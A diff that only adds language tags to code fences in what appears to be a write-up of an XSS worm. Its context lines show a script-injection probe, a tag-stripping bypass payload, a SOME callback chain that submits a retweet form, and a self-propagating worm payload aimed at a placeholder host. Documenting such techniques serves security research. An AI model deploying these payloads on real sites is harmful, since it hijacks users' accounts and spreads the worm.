@@ -24,7 +24,7 @@ worm.
 
 1. **Identify `</script>` injection:**
 
-   ```
+   ```text
    </script><b>PROBE</b>
    ```
 
@@ -32,7 +32,7 @@ worm.
 
 1. **Bypass HTML tag stripping:**
 
-   ```
+   ```html
    <</<x>/script/test000><</</x><x>svg onload=alert()></><script>1<\x>2
    ```
 
@@ -64,7 +64,7 @@ worm.
 
 2. **SOME chain to invoke intent actions:**
 
-   ```
+   ```text
    callback=__twttr/frames[0].retweet_btn_form.submit
    # JS: (iframeElement / frames[0].retweet_btn_form.submit)(data)
    # = frames[0].retweet_btn_form.submit called as side effect of division
@@ -72,7 +72,7 @@ worm.
 
 3. **Worm payload:**
 
-   ```
+   ```html
    <</x>/script><iframe id=__twttr src=/intent/retweet?tweet_id=WORM_TWEET_ID></iframe>
    <script src=//syndication.target.example.com/timeline/profile?callback=__twttr/alert;user_id=12></script>
    <script src=//syndication.target.example.com/timeline/profile?callback=__twttr/frames[0].retweet_btn_form.submit;user_id=12>
@@ -113,7 +113,7 @@ Content-Type: application/javascript
 
 ### Tag-Stripping Bypass Fuzzing
 
-```
+```html
 <</<x>/script/test000><</</x><x>svg onload=alert()></><script>1<\x>2
 → </script/test000><svg onload=alert()>
 ```
